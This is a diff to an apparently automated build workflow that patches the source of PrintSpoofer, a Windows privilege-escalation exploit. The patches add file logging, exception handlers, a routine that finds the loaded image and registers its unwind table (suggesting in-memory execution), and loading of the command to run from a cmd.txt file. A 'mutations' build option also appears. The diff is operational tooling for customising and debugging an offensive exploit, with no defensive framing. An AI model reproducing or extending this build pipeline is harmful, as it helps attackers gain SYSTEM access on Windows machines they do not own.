@@ -3,7 +3,7 @@ on:
   workflow_dispatch:
     inputs:
       apply_patches:
-        description: 'apply cmd.txt patch + CRT define'
+        description: 'apply cmd.txt patch + unwind fix'
         type: boolean
         default: true
       apply_mutations:
@@ -48,7 +48,71 @@ jobs:
           p = "PrintSpoofer/PrintSpoofer.cpp"
           s = open(p, encoding="utf-8").read()
 
-          helper = r'''
+          prelude = r'''
+          #include <stdio.h>
+          #include <stdarg.h>
+          #include <wchar.h>
+          #pragma comment(lib, "ntdll.lib")
+
+          static void Plog(const wchar_t* fmt, ...)
+          {
+              wchar_t buf[1024];
+              va_list ap;
+              va_start(ap, fmt);
+              vswprintf_s(buf, 1024, fmt, ap);
+              va_end(ap);
+              wcscat_s(buf, 1024, L"\r\n");
+              HANDLE h = CreateFileW(L"C:\\Windows\\Temp\\plog.txt",
+                  FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE,
+                  NULL, OPEN_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+              if (h == INVALID_HANDLE_VALUE) return;
+              char mb[2048];
+              int n = WideCharToMultiByte(CP_ACP, 0, buf, -1, mb, 2048, NULL, NULL);
+              if (n > 1) { DWORD w; WriteFile(h, mb, n - 1, &w, NULL); }
+              CloseHandle(h);
+          }
+
+          static LONG CALLBACK VehLog(PEXCEPTION_POINTERS p)
+          {
+              Plog(L"EXC code=0x%08X addr=%p", (unsigned)p->ExceptionRecord->ExceptionCode,
+                   (void*)p->ExceptionRecord->ExceptionAddress);
+              return EXCEPTION_CONTINUE_SEARCH;
+          }
+
+          static LONG WINAPI TopLevelFilter(PEXCEPTION_POINTERS p)
+          {
+              Plog(L"TOPLEVEL code=0x%08X", (unsigned)p->ExceptionRecord->ExceptionCode);
+              Sleep(8000);
+              return EXCEPTION_EXECUTE_HANDLER;
+          }
+
+          static void FixUnwind(void)
+          {
+              PBYTE p = (PBYTE)(void*)&FixUnwind;
+              PBYTE base = NULL;
+              MEMORY_BASIC_INFORMATION mbi;
+              for (SIZE_T i = 0; i < 0x400000; i += 0x1000)
+              {
+                  if (!VirtualQuery(p - i, &mbi, sizeof(mbi))) break;
+                  if (mbi.State != MEM_COMMIT) continue;
+                  if (mbi.Protect & (PAGE_NOACCESS | PAGE_GUARD)) continue;
+                  if (*(PWORD)(p - i) == 0x5A4D) { base = p - i; break; }
+              }
+              if (!base) { Plog(L"unwind: no MZ found"); return; }
+              PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)base;
+              if (dos->e_lfanew <= 0 || dos->e_lfanew > 0x1000) { Plog(L"unwind: bad e_lfanew"); return; }
+              PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)(base + dos->e_lfanew);
+              if (nt->Signature != IMAGE_NT_SIGNATURE) { Plog(L"unwind: bad NT"); return; }
+              DWORD rva = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION].VirtualAddress;
+              DWORD sz  = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION].Size;
+              if (!rva || !sz) { Plog(L"unwind: no pdata dir"); return; }
+              if (RtlAddFunctionTable((PRUNTIME_FUNCTION)(base + rva),
+                      sz / sizeof(RUNTIME_FUNCTION), (DWORD64)base))
+                  Plog(L"unwind: registered %lu entries at %p", sz / sizeof(RUNTIME_FUNCTION), base);
+              else
+                  Plog(L"unwind: RtlAddFunctionTable failed %lu", GetLastError());
+          }
+
           static BOOL LoadCommandFromFile(LPWSTR* ppwsz)
           {
               wchar_t wszPath[MAX_PATH] = { 0 };
@@ -74,16 +138,29 @@ jobs:
               *ppwsz = wszBuf;
               return TRUE;
           }
+          '''
+          s = s.replace("int wmain", prelude + "\nint wmain", 1)
 
-          int wmain'''
-          s = s.replace("int wmain", helper, 1)
           s = s.replace('if (!g_pwszCommandLine)',
-                        'if (!g_pwszCommandLine) LoadCommandFromFile(&g_pwszCommandLine);\n\n\tif (!g_pwszCommandLine)', 1)
+                        'FixUnwind();\n\tAddVectoredExceptionHandler(1, VehLog);\n'
+                        '\tSetUnhandledExceptionFilter(TopLevelFilter);\n\n'
+                        '\tif (!g_pwszCommandLine) LoadCommandFromFile(&g_pwszCommandLine);\n\n'
+                        '\tif (!g_pwszCommandLine)', 1)
+
+          s = s.replace(r'wsprintfW(wszServerName, L"\\\\%ws", wszComputerName);',
+                        r'wsprintfW(wszServerName, L"\\\\%ws", wszComputerName);'
+                        + '\n\tPlog(L"names: pipe=%ws server=%ws", wszPipeName, wszServerName);', 1)
+
+          s = s.replace('RpcTryExcept', 'Plog(L"rpc enter");\n\tRpcTryExcept', 1)
+          s = s.replace('RpcEndExcept', 'RpcEndExcept\n\tPlog(L"rpc exit");', 1)
+
           assert s.count('LoadCommandFromFile') == 2
+          assert 'names: pipe=' in s
+          assert s.count('Plog(L"rpc enter")') == 1
           open(p, "w", encoding="utf-8").write(s)
           PYEOF
           python patch.py
-          grep -c LoadCommandFromFile PrintSpoofer/PrintSpoofer.cpp
+          grep -c FixUnwind PrintSpoofer/PrintSpoofer.cpp
 
       - name: CRT define
         if: ${{ inputs.apply_patches }}
